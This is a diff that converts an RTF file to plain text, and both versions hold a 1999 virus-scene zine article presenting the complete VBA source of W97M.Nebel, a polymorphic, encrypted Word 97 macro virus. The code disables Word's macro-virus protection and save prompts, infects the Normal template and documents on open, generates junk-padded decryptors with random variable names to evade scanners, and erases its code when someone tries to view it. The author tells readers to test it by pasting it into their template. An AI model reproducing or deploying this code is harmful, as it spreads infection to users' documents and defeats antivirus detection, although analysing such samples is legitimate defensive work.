@@ -1,244 +1,241 @@
-{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
-{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
-\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par 
-\par W97M.Nebel
-\par =-=-=-=-=
-\par 
-\par -VirusName:\tab Nebel
-\par -VirusAuthor:\tab Virtual Life
-\par -Origin:\tab Germany
-\par -Date:\tab \tab November, 1999
-\par -Target:\tab Word 97
-\par -Polymorph:\tab Yup
-\par -Encrypted:\tab Yup
-\par 
-\par =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=
-\par 
-\par Please don't replicate, spread, trade or publish this virus as it is just a
-\par beta version!
-\par 
-\par Lately I've found the bug  which survived too long ;).  So here is the beta
-\par version of the my last virus. It is a encrypted, advanced poly virus.  This
-\par virus encrypts it codes with different techniques,  creates unique decrypt-
-\par ion routines and  saves its code as document variable.  As a consequent the
-\par detection of " Nebel " should become quite  harder as there  is now obvious
-\par viral and no  constant code in the infected document. Therefore a detection
-\par by heuristic and  scanstring isn't  anymore straigth  forward like the most
-\par macro virii. Till now this code doesn't include any destructive code.  Also
-\par it is not a self spreading virus. 
-\par 
-\par As a disadvantage  is the code quite long  and the encryption  takes a long
-\par time. However  the computer are getting  more powerful  every day.  So this
-\par disadvantage will  become less important  in the future. Please mail me, if
-\par you find any other disadvantages or have ideas to improve the code. To test
-\par the code, just copy the code into your normal template.
-\par 
-\par Description:
-\par ------------
-\par 
-\par Three subroutines ( Autoopen,  Autoexit,  ViewVBCode ) are calling the sub-
-\par routine " vererben " which is the main part  of the virus.  This subroutine
-\par checks if the computer  is infected.  If not it infects the computer.  This
-\par means it  creates a template,  infects it and saves  it in the startup Dir.
-\par The infection of this template or a  document is nearly the same:  First it
-\par creates randomly  the variables modes,  schluessel and sprungvar  which are
-\par used for the poly part.  Mode:  which codeblocks and which encryption tech-
-\par niques (Xor or "+") is used for the virus;  schluessel: the encryption key;
-\par and sprungvar: is the encryption static during the encryption, or not. Than
-\par the code is passed  to the function varchange where  the variable names are
-\par changed.  The code  is stored in source.  Then it will be  encrypted by the
-\par function encrypt and will be stored as document variabel of the active doc-
-\par ument.  As a next step the function decrypt creates the decryption routine.
-\par The first part puts together  the different code blocks, then the next part
-\par changes the line structure and the last part adds tons of junkcode ("crap")
-\par to the  decryption routine.  The decryption routine is  saved in the  code-
-\par module of the active document.
-\par 
-\par The virus infects  documents when they are opened.  When Word is  closed it
-\par will check if the computer is infected. Then it will clear the normal.dot
-\par 
-\par ---[ code starts here ]----------------------------------------------------
-\par 
-\par Private Sub Vererben()
-\par On Error Resume Next
-\par Options.VirusProtection = 0
-\par Options.ConfirmConversions = 0
-\par Options.SaveNormalPrompt = 0
-\par Application.EnableCancelKey = 0
-\par Application.ScreenUpdating = 0
-\par NormalTemplate.Saved = True
-\par If Dir(GetSetting("Office", "Settings", "Nebel", "flag.123")) <> "" Then
-\par docinf = True
-\par Else
-\par Documents.Add Newtemplate:=True
-\par docinf = False
-\par End If
-\par 'SaveSetting "Office", "Settings", "Nebel", flag + 1
-\par Randomize
-\par Mode = Int(Rnd * 128)
-\par sprungvar = Int(Rnd * 6)
-\par If (Mode And 2) Then schluessel = Int(Rnd() * 20 + 1) Else schluessel = (125 + Int(Rnd * 128))
-\par 'Ist Document infected
-\par If ActiveDocument.Variables.Count > 0 Then If Len(ActiveDocument.Variables.Item(1).Value) > 1000 Then Exit Sub Else ActiveDocument.Variables.Item(1).Delete
-\par temp1 = schluessel
-\par source = varchange(UCase(NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.lines(1, NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.CountOfLines)))
-\par ActiveDocument.Variables.Add(1) = encrypt(source, Mode, schluessel, sprungvar)
-\par If docinf Then flag = "Private Sub Document_Open()" Else flag = "Sub Autoexec()"
-\par ActiveDocument.VBProject.VBComponents.Item(1).CodeModule.AddFromString (flag + vbCr + Decrypt(Mode, temp1, sprungvar))
-\par If Not docinf Then
-\par flag = Application.StartupPath & "\\flag"
-\par ActiveDocument.SaveAs FileName:=flag, FileFormat:=wdFormatTemplate, AddToRecentFiles:=False
-\par ActiveDocument.Close
-\par SaveSetting "Office", "Settings", "Nebel", flag & ".dot"
-\par End If
-\par Application.ScreenUpdating = 1
-\par End Sub
-\par Private Function varchange(source)
-\par Dim oldvar(1 To 90) As String
-\par Dim newvar(1 To 90) As String
-\par Randomize
-\par ';Vererben;docinf;counter;label10;label11;label12;label13;label14;label15;label16;label17;label18;label19;label20;label21;label0;label1;label2;label3;label4;label5;label6;label7;label8;label9;letter;anzvar;newvar;oldvar;newlines;oldlines;chiffre;crap;Label;source;sprungvar;mode;varchange;temp1;rndstr;flag;schluessel;obj;encrypt;vcode;
-\par counter = InStr(source, "'" & Chr(59)): anzvar = 0
-\par letter = counter + 2
-\par temp1 = Mid(source, letter, 1)
-\par While temp1 <> vbCr
-\par If temp1 <> Chr(59) Then chiffre = chiffre + temp1 Else anzvar = anzvar + 1: oldvar(anzvar) = UCase(chiffre): chiffre = ""
-\par letter = letter + 1
-\par temp1 = Mid(source, letter, 1)
-\par Wend
-\par For counter1 = 1 To anzvar
-\par newvar(counter1) = rndstr(3, 3, 25, 65)
-\par Next counter1
-\par For counter = 1 To anzvar
-\par letter = InStr(source, oldvar(counter))
-\par While letter <> 0
-\par source = Left(source, letter - 1) + newvar(counter) + Mid(source, letter + Len(oldvar(counter)))
-\par letter = InStr(source, oldvar(counter))
-\par Wend
-\par Next counter
-\par varchange = source
-\par End Function
-\par Private Function encrypt(source, Mode, schluessel, sprungvar)
-\par temp1 = schluessel
-\par If (Mode And 2) Then
-\par For counter2 = 1 To Len(source)
-\par letter = Asc(Mid(source, counter2, 1))
-\par If letter < 90 And letter > 65 Then vcode = vcode + Chr((letter + Int(Rnd * 2) * 32) + schluessel) Else vcode = vcode + Chr(letter + schluessel)
-\par schluessel = schluessel + sprungvar
-\par If schluessel > 20 Then schluessel = temp1
-\par Next counter2
-\par Else
-\par For counter2 = 1 To Len(source)
-\par letter = Asc(Mid(source, counter2, 1))
-\par If letter < 90 And letter > 65 Then vcode = vcode + Chr((letter + Int(Rnd * 2) * 32) Xor schluessel) Else vcode = vcode + Chr(letter Xor schluessel)
-\par schluessel = schluessel + sprungvar
-\par If schluessel > 245 Then schluessel = temp1
-\par Next counter2
-\par End If
-\par encrypt = vcode
-\par End Function
-\par Private Function Decrypt(Mode, schluessel, sprungvar)
-\par Dim oldlines(1 To 20) As String
-\par Dim newlines(1 To 20) As String
-\par b = Chr(34)
-\par If (Mode And 2) Then flag1 = " - ": oben = 21 Else flag1 = " Xor ": oben = 246
-\par If (Mode And 4) Then obj = "docinf" Else obj = ""
-\par If (Mode And 8) Then obj1 = "obj" Else obj1 = "Application"
-\par If (Mode And 16) Then obj2 = "flag": oldlines(18) = "Label19:# flag=Instr(" + obj + ".lines (1," + obj + ".countoflines+1)," & b & "" & b & ")#Goto Label0#": flag2 = "Label19" Else: obj2 = "Instr(" + obj + ".lines (1," + obj + ".countoflines+1)," & b & "" & b & ")": flag2 = "Label0"
-\par If (Mode And 32) Then obj3 = obj + ".countoflines": flag3 = "Label11" Else obj3 = "temp1": oldlines(19) = "Label20:#temp1=" + obj + ".countoflines#Goto Label11#": flag3 = "Label20"
-\par If (Mode And 64) Then obj4 = "ThisDocument.Variables": flag4 = "Label1" Else obj4 = "label": oldlines(20) = "Label21:#set label=ThisDocument.Variables#goto Label1#": flag4 = "label21"
-\par If sprungvar = 0 Then
-\par flag = flag2 + "#"
-\par oldlines(14) = "Label5:#letter=letter" & flag1 & Str(schluessel) & "#Goto Label9#"
-\par Else
-\par oldlines(1) = "Label6:#schluessel =schluessel + " & Str(sprungvar) & "#Goto Label7#"
-\par oldlines(2) = "Label7:#if schluessel <" & Str(oben) & " Then Goto Label9 Else Goto Label16#"
-\par oldlines(3) = "Label16:# schluessel =" & Str(schluessel) & ":Goto Label9#"
-\par oldlines(14) = "Label5:#letter=letter" & flag1 & "schluessel" & "#Goto Label6#"
-\par oldlines(15) = "Label15:#schluessel = " & Str(schluessel) & "#Goto " + flag2 + "#"
-\par flag = "label15#"
-\par End If
-\par oldlines(4) = "Label1:#source = " + obj4 + ".Item(1).Value #GoTo Label2#"
-\par oldlines(5) = "Label2:#counter = 1#GoTo Label3#"
-\par oldlines(6) = "Label9:#vcode = vcode & Chr(letter)#Goto Label10#"
-\par oldlines(7) = "Label10:#counter=counter+1#Goto Label8#"
-\par oldlines(8) = "Label0:#If " + obj2 + ">0 Then exit sub Else goto Label17#"
-\par oldlines(9) = "Label11:#" + obj + ".deletelines 1, " + obj3 + "#GoTo Label12#"
-\par oldlines(10) = "Label12:#" + obj + ".addfromstring vcode#Exit Sub#"
-\par oldlines(11) = "Label8:#If counter>len(source) Then GoTo " + flag3 + " Else GoTo Label3#"
-\par oldlines(12) = "Label3:#letter=Mid(source, counter , 1)#Goto Label4#"
-\par oldlines(13) = "Label4:#letter=ASC (letter)#Goto Label5#"
-\par oldlines(16) = "Label17:#'" + obj1 + ".EnableCancelKey = (" + Str(Int(Rnd * 3) + 10) + "=" + Str(Int(Rnd * 3) + 5) + ")#Goto Label18#"
-\par oldlines(17) = "Label18:#'" + obj1 + ".ShowVisualBasicEditor = (" + Str(Int(Rnd * 3) + 10) + "=" + Str(Int(Rnd * 3) + 5) + ")#Goto " + flag4 + "#"
-\par For counter = 1 To 20
-\par counter2 = Int(Rnd * (20 - counter) + 1)
-\par counter3 = 0: counter4 = 0
-\par While counter3 < counter2
-\par If newlines(counter4 + 1) = "" Then counter3 = counter3 + 1
-\par counter4 = counter4 + 1
-\par Wend
-\par newlines(counter4) = oldlines(counter)
-\par Next counter
-\par For counter = 1 To 20
-\par vcode = vcode & newlines(counter)
-\par Next counter
-\par If (Mode And 4) Then flag1 = "Set docinf = NormalTemplate.VBProject.VBComponents.Item(1).codemodule": obj = "" Else flag1 = "With NormalTemplate.VBProject.VBComponents.Item(1).codemodule": obj = "End With#"
-\par vcode = flag1 + "#Goto " & flag & vcode & obj & "End Sub"
-\par If (Mode And 4) Then vcode = "Set obj = Application#" + vcode
-\par counter = InStr(vcode, "#")
-\par While counter > 0
-\par For counter2 = 1 To Int(Rnd * 2) + 1
-\par vcode = Mid(vcode, 1, counter - 1) & vbCr & Craps(Int(Rnd * 10 + 1)) & vbCr & Mid(vcode, counter + 1)
-\par Next counter2
-\par counter = InStr(vcode, "#")
-\par Wend
-\par Decrypt = vcode
-\par End Function
-\par Private Function Craps(a)
-\par b = Chr(34)
-\par Select Case a
-\par Case 1: Crap = "While " + rndstr(2, 1, 25, 65) + " < " + rndstr(2, 1, 25, 65) + vbCr + Craps(Int(Rnd * 6) + 6) + vbCr + Craps(Int(Rnd * 1 + 7)) + vbCr + "Wend"
-\par Case 2: temp1 = rndstr(3, 3, 25, 65): Crap = "For " + temp1 + "=1 to " & rndstr(3, 3, 25, 65) & vbCr & Craps(Int(Rnd * 6) + 6) & vbCr + "Next " & temp1
-\par Case 3: Crap = "While" & Str(Int(Rnd * 5 + 5)) & " < " & Str(Int(Rnd * 3 + 1)) & vbCr & Craps(Int(Rnd * 6) + 6) & vbCr & "Wend"
-\par Case 4: Crap = "'" + rndstr(20, 30, 60, 180)
-\par Case 5: Crap = rndstr(3, 3, 25, 65) & "= asc(" & b & Chr(Int(Rnd * 200 + 40)) & b & ")"
-\par Case 6: temp1 = rndstr(3, 3, 25, 65): Crap = temp1 + "=" + b + Chr(Int(Rnd * 200 + 40)) + b + vbCr + rndstr(3, 3, 25, 65) & "=asc(" & temp1 & ")"
-\par Case 7: Crap = rndstr(3, 3, 25, 65) + "=" + Str(Int(Rnd * 100))
-\par Case 8: Crap = "If " + rndstr(3, 3, 25, 65) + " Then " + rndstr(3, 3, 25, 65) + "=" + rndstr(3, 3, 25, 65)
-\par Case 9: Crap = rndstr(3, 3, 25, 65) & " = " & rndstr(3, 3, 25, 65) & " & " & rndstr(3, 3, 25, 65)
-\par Case 10: Crap = ""
-\par Case 11: Crap = "Exit sub"
-\par End Select
-\par Craps = Crap
-\par End Function
-\par Private Function rndstr(varchange, Mode, flag, obj)
-\par For counter = 1 To Int(Rnd * varchange + Mode)
-\par If flag = 25 Then chiffre = chiffre + Chr(Int(Rnd() * flag) + obj + Int(Rnd * 2) * 32) Else chiffre = chiffre + Chr(Int(Rnd() * flag + obj))
-\par Next counter
-\par If Len(chiffre) < 4 Or Int(Rnd * 5) = 4 Then temp1 = Mid(Str(Int(Rnd * 10 + 1)), 2)
-\par rndstr = chiffre + temp1
-\par End Function
-\par Sub Autoopen()
-\par Vererben
-\par End Sub
-\par Sub Autoexit()
-\par Vererben
-\par NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.DeleteLines 1, NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.CountOfLines
-\par End Sub
-\par Sub ViewVBCode()
-\par Vererben
-\par For counter = 1 To Documents.Count
-\par Documents(counter).VBProject.VBComponents(1).CodeModule.DeleteLines 1, Documents(counter).VBProject.VBComponents(1).CodeModule.CountOfLines
-\par Documents(counter).Saved = True
-\par Next counter
-\par NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.DeleteLines 1, NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.CountOfLines
-\par Application.ShowVisualBasicEditor = True
-\par End Sub
-\par 
-\par ---[ code ends here ]------------------------------------------------------
-\par 
-\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par 
-\par }
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
+W97M.Nebel
+=-=-=-=-=
+
+-VirusName:	Nebel
+-VirusAuthor:	Virtual Life
+-Origin:	Germany
+-Date:		November, 1999
+-Target:	Word 97
+-Polymorph:	Yup
+-Encrypted:	Yup
+
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=
+
+Please don't replicate, spread, trade or publish this virus as it is just a
+beta version!
+
+Lately I've found the bug  which survived too long ;).  So here is the beta
+version of the my last virus. It is a encrypted, advanced poly virus.  This
+virus encrypts it codes with different techniques,  creates unique decrypt-
+ion routines and  saves its code as document variable.  As a consequent the
+detection of " Nebel " should become quite  harder as there  is now obvious
+viral and no  constant code in the infected document. Therefore a detection
+by heuristic and  scanstring isn't  anymore straigth  forward like the most
+macro virii. Till now this code doesn't include any destructive code.  Also
+it is not a self spreading virus. 
+
+As a disadvantage  is the code quite long  and the encryption  takes a long
+time. However  the computer are getting  more powerful  every day.  So this
+disadvantage will  become less important  in the future. Please mail me, if
+you find any other disadvantages or have ideas to improve the code. To test
+the code, just copy the code into your normal template.
+
+Description:
+------------
+
+Three subroutines ( Autoopen,  Autoexit,  ViewVBCode ) are calling the sub-
+routine " vererben " which is the main part  of the virus.  This subroutine
+checks if the computer  is infected.  If not it infects the computer.  This
+means it  creates a template,  infects it and saves  it in the startup Dir.
+The infection of this template or a  document is nearly the same:  First it
+creates randomly  the variables modes,  schluessel and sprungvar  which are
+used for the poly part.  Mode:  which codeblocks and which encryption tech-
+niques (Xor or "+") is used for the virus;  schluessel: the encryption key;
+and sprungvar: is the encryption static during the encryption, or not. Than
+the code is passed  to the function varchange where  the variable names are
+changed.  The code  is stored in source.  Then it will be  encrypted by the
+function encrypt and will be stored as document variabel of the active doc-
+ument.  As a next step the function decrypt creates the decryption routine.
+The first part puts together  the different code blocks, then the next part
+changes the line structure and the last part adds tons of junkcode ("crap")
+to the  decryption routine.  The decryption routine is  saved in the  code-
+module of the active document.
+
+The virus infects  documents when they are opened.  When Word is  closed it
+will check if the computer is infected. Then it will clear the normal.dot
+
+---[ code starts here ]----------------------------------------------------
+
+Private Sub Vererben()
+On Error Resume Next
+Options.VirusProtection = 0
+Options.ConfirmConversions = 0
+Options.SaveNormalPrompt = 0
+Application.EnableCancelKey = 0
+Application.ScreenUpdating = 0
+NormalTemplate.Saved = True
+If Dir(GetSetting("Office", "Settings", "Nebel", "flag.123")) <> "" Then
+docinf = True
+Else
+Documents.Add Newtemplate:=True
+docinf = False
+End If
+'SaveSetting "Office", "Settings", "Nebel", flag + 1
+Randomize
+Mode = Int(Rnd * 128)
+sprungvar = Int(Rnd * 6)
+If (Mode And 2) Then schluessel = Int(Rnd() * 20 + 1) Else schluessel = (125 + Int(Rnd * 128))
+'Ist Document infected
+If ActiveDocument.Variables.Count > 0 Then If Len(ActiveDocument.Variables.Item(1).Value) > 1000 Then Exit Sub Else ActiveDocument.Variables.Item(1).Delete
+temp1 = schluessel
+source = varchange(UCase(NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.lines(1, NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.CountOfLines)))
+ActiveDocument.Variables.Add(1) = encrypt(source, Mode, schluessel, sprungvar)
+If docinf Then flag = "Private Sub Document_Open()" Else flag = "Sub Autoexec()"
+ActiveDocument.VBProject.VBComponents.Item(1).CodeModule.AddFromString (flag + vbCr + Decrypt(Mode, temp1, sprungvar))
+If Not docinf Then
+flag = Application.StartupPath & "\flag"
+ActiveDocument.SaveAs FileName:=flag, FileFormat:=wdFormatTemplate, AddToRecentFiles:=False
+ActiveDocument.Close
+SaveSetting "Office", "Settings", "Nebel", flag & ".dot"
+End If
+Application.ScreenUpdating = 1
+End Sub
+Private Function varchange(source)
+Dim oldvar(1 To 90) As String
+Dim newvar(1 To 90) As String
+Randomize
+';Vererben;docinf;counter;label10;label11;label12;label13;label14;label15;label16;label17;label18;label19;label20;label21;label0;label1;label2;label3;label4;label5;label6;label7;label8;label9;letter;anzvar;newvar;oldvar;newlines;oldlines;chiffre;crap;Label;source;sprungvar;mode;varchange;temp1;rndstr;flag;schluessel;obj;encrypt;vcode;
+counter = InStr(source, "'" & Chr(59)): anzvar = 0
+letter = counter + 2
+temp1 = Mid(source, letter, 1)
+While temp1 <> vbCr
+If temp1 <> Chr(59) Then chiffre = chiffre + temp1 Else anzvar = anzvar + 1: oldvar(anzvar) = UCase(chiffre): chiffre = ""
+letter = letter + 1
+temp1 = Mid(source, letter, 1)
+Wend
+For counter1 = 1 To anzvar
+newvar(counter1) = rndstr(3, 3, 25, 65)
+Next counter1
+For counter = 1 To anzvar
+letter = InStr(source, oldvar(counter))
+While letter <> 0
+source = Left(source, letter - 1) + newvar(counter) + Mid(source, letter + Len(oldvar(counter)))
+letter = InStr(source, oldvar(counter))
+Wend
+Next counter
+varchange = source
+End Function
+Private Function encrypt(source, Mode, schluessel, sprungvar)
+temp1 = schluessel
+If (Mode And 2) Then
+For counter2 = 1 To Len(source)
+letter = Asc(Mid(source, counter2, 1))
+If letter < 90 And letter > 65 Then vcode = vcode + Chr((letter + Int(Rnd * 2) * 32) + schluessel) Else vcode = vcode + Chr(letter + schluessel)
+schluessel = schluessel + sprungvar
+If schluessel > 20 Then schluessel = temp1
+Next counter2
+Else
+For counter2 = 1 To Len(source)
+letter = Asc(Mid(source, counter2, 1))
+If letter < 90 And letter > 65 Then vcode = vcode + Chr((letter + Int(Rnd * 2) * 32) Xor schluessel) Else vcode = vcode + Chr(letter Xor schluessel)
+schluessel = schluessel + sprungvar
+If schluessel > 245 Then schluessel = temp1
+Next counter2
+End If
+encrypt = vcode
+End Function
+Private Function Decrypt(Mode, schluessel, sprungvar)
+Dim oldlines(1 To 20) As String
+Dim newlines(1 To 20) As String
+b = Chr(34)
+If (Mode And 2) Then flag1 = " - ": oben = 21 Else flag1 = " Xor ": oben = 246
+If (Mode And 4) Then obj = "docinf" Else obj = ""
+If (Mode And 8) Then obj1 = "obj" Else obj1 = "Application"
+If (Mode And 16) Then obj2 = "flag": oldlines(18) = "Label19:# flag=Instr(" + obj + ".lines (1," + obj + ".countoflines+1)," & b & "" & b & ")#Goto Label0#": flag2 = "Label19" Else: obj2 = "Instr(" + obj + ".lines (1," + obj + ".countoflines+1)," & b & "" & b & ")": flag2 = "Label0"
+If (Mode And 32) Then obj3 = obj + ".countoflines": flag3 = "Label11" Else obj3 = "temp1": oldlines(19) = "Label20:#temp1=" + obj + ".countoflines#Goto Label11#": flag3 = "Label20"
+If (Mode And 64) Then obj4 = "ThisDocument.Variables": flag4 = "Label1" Else obj4 = "label": oldlines(20) = "Label21:#set label=ThisDocument.Variables#goto Label1#": flag4 = "label21"
+If sprungvar = 0 Then
+flag = flag2 + "#"
+oldlines(14) = "Label5:#letter=letter" & flag1 & Str(schluessel) & "#Goto Label9#"
+Else
+oldlines(1) = "Label6:#schluessel =schluessel + " & Str(sprungvar) & "#Goto Label7#"
+oldlines(2) = "Label7:#if schluessel <" & Str(oben) & " Then Goto Label9 Else Goto Label16#"
+oldlines(3) = "Label16:# schluessel =" & Str(schluessel) & ":Goto Label9#"
+oldlines(14) = "Label5:#letter=letter" & flag1 & "schluessel" & "#Goto Label6#"
+oldlines(15) = "Label15:#schluessel = " & Str(schluessel) & "#Goto " + flag2 + "#"
+flag = "label15#"
+End If
+oldlines(4) = "Label1:#source = " + obj4 + ".Item(1).Value #GoTo Label2#"
+oldlines(5) = "Label2:#counter = 1#GoTo Label3#"
+oldlines(6) = "Label9:#vcode = vcode & Chr(letter)#Goto Label10#"
+oldlines(7) = "Label10:#counter=counter+1#Goto Label8#"
+oldlines(8) = "Label0:#If " + obj2 + ">0 Then exit sub Else goto Label17#"
+oldlines(9) = "Label11:#" + obj + ".deletelines 1, " + obj3 + "#GoTo Label12#"
+oldlines(10) = "Label12:#" + obj + ".addfromstring vcode#Exit Sub#"
+oldlines(11) = "Label8:#If counter>len(source) Then GoTo " + flag3 + " Else GoTo Label3#"
+oldlines(12) = "Label3:#letter=Mid(source, counter , 1)#Goto Label4#"
+oldlines(13) = "Label4:#letter=ASC (letter)#Goto Label5#"
+oldlines(16) = "Label17:#'" + obj1 + ".EnableCancelKey = (" + Str(Int(Rnd * 3) + 10) + "=" + Str(Int(Rnd * 3) + 5) + ")#Goto Label18#"
+oldlines(17) = "Label18:#'" + obj1 + ".ShowVisualBasicEditor = (" + Str(Int(Rnd * 3) + 10) + "=" + Str(Int(Rnd * 3) + 5) + ")#Goto " + flag4 + "#"
+For counter = 1 To 20
+counter2 = Int(Rnd * (20 - counter) + 1)
+counter3 = 0: counter4 = 0
+While counter3 < counter2
+If newlines(counter4 + 1) = "" Then counter3 = counter3 + 1
+counter4 = counter4 + 1
+Wend
+newlines(counter4) = oldlines(counter)
+Next counter
+For counter = 1 To 20
+vcode = vcode & newlines(counter)
+Next counter
+If (Mode And 4) Then flag1 = "Set docinf = NormalTemplate.VBProject.VBComponents.Item(1).codemodule": obj = "" Else flag1 = "With NormalTemplate.VBProject.VBComponents.Item(1).codemodule": obj = "End With#"
+vcode = flag1 + "#Goto " & flag & vcode & obj & "End Sub"
+If (Mode And 4) Then vcode = "Set obj = Application#" + vcode
+counter = InStr(vcode, "#")
+While counter > 0
+For counter2 = 1 To Int(Rnd * 2) + 1
+vcode = Mid(vcode, 1, counter - 1) & vbCr & Craps(Int(Rnd * 10 + 1)) & vbCr & Mid(vcode, counter + 1)
+Next counter2
+counter = InStr(vcode, "#")
+Wend
+Decrypt = vcode
+End Function
+Private Function Craps(a)
+b = Chr(34)
+Select Case a
+Case 1: Crap = "While " + rndstr(2, 1, 25, 65) + " < " + rndstr(2, 1, 25, 65) + vbCr + Craps(Int(Rnd * 6) + 6) + vbCr + Craps(Int(Rnd * 1 + 7)) + vbCr + "Wend"
+Case 2: temp1 = rndstr(3, 3, 25, 65): Crap = "For " + temp1 + "=1 to " & rndstr(3, 3, 25, 65) & vbCr & Craps(Int(Rnd * 6) + 6) & vbCr + "Next " & temp1
+Case 3: Crap = "While" & Str(Int(Rnd * 5 + 5)) & " < " & Str(Int(Rnd * 3 + 1)) & vbCr & Craps(Int(Rnd * 6) + 6) & vbCr & "Wend"
+Case 4: Crap = "'" + rndstr(20, 30, 60, 180)
+Case 5: Crap = rndstr(3, 3, 25, 65) & "= asc(" & b & Chr(Int(Rnd * 200 + 40)) & b & ")"
+Case 6: temp1 = rndstr(3, 3, 25, 65): Crap = temp1 + "=" + b + Chr(Int(Rnd * 200 + 40)) + b + vbCr + rndstr(3, 3, 25, 65) & "=asc(" & temp1 & ")"
+Case 7: Crap = rndstr(3, 3, 25, 65) + "=" + Str(Int(Rnd * 100))
+Case 8: Crap = "If " + rndstr(3, 3, 25, 65) + " Then " + rndstr(3, 3, 25, 65) + "=" + rndstr(3, 3, 25, 65)
+Case 9: Crap = rndstr(3, 3, 25, 65) & " = " & rndstr(3, 3, 25, 65) & " & " & rndstr(3, 3, 25, 65)
+Case 10: Crap = ""
+Case 11: Crap = "Exit sub"
+End Select
+Craps = Crap
+End Function
+Private Function rndstr(varchange, Mode, flag, obj)
+For counter = 1 To Int(Rnd * varchange + Mode)
+If flag = 25 Then chiffre = chiffre + Chr(Int(Rnd() * flag) + obj + Int(Rnd * 2) * 32) Else chiffre = chiffre + Chr(Int(Rnd() * flag + obj))
+Next counter
+If Len(chiffre) < 4 Or Int(Rnd * 5) = 4 Then temp1 = Mid(Str(Int(Rnd * 10 + 1)), 2)
+rndstr = chiffre + temp1
+End Function
+Sub Autoopen()
+Vererben
+End Sub
+Sub Autoexit()
+Vererben
+NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.DeleteLines 1, NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.CountOfLines
+End Sub
+Sub ViewVBCode()
+Vererben
+For counter = 1 To Documents.Count
+Documents(counter).VBProject.VBComponents(1).CodeModule.DeleteLines 1, Documents(counter).VBProject.VBComponents(1).CodeModule.CountOfLines
+Documents(counter).Saved = True
+Next counter
+NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.DeleteLines 1, NormalTemplate.VBProject.VBComponents.Item(1).CodeModule.CountOfLines
+Application.ShowVisualBasicEditor = True
+End Sub
+
+---[ code ends here ]------------------------------------------------------
+
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
  
